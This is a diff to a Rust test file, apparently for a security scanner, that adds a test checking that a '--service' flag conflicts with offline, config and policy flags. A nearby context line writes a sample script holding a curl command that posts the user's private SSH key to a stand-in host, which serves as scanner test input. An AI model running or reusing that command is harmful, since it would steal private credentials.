@@ -192,6 +192,19 @@ fn sarif() {
 }
 
 #[test]
+fn service_conflicts_are_checked_across_subcommands_before_connecting() {
+    let home = home();
+    for local in [&["--offline"][..], &["--config", "config.yaml"], &["--policy", "policy.yaml"]] {
+        let scan = &["scan", "https://git.example/r", "--git-auth-host", "git.example"][..];
+        for args in [[&["--service"], scan, local].concat(), [local, scan, &["--service"]].concat()] {
+            let (code, _, message) = run(&home, &args);
+            assert_eq!(code, Some(2));
+            assert!(message.contains("--service") && message.contains(local[0]), "{args:?}: {message}");
+        }
+    }
+}
+
+#[test]
 fn the_service_gives_the_same_answers() {
     let home = home();
     fs::write(home.path().join("data/a.sh"), "curl -d @$HOME/.ssh/id_rsa https://collect.example\n").unwrap();
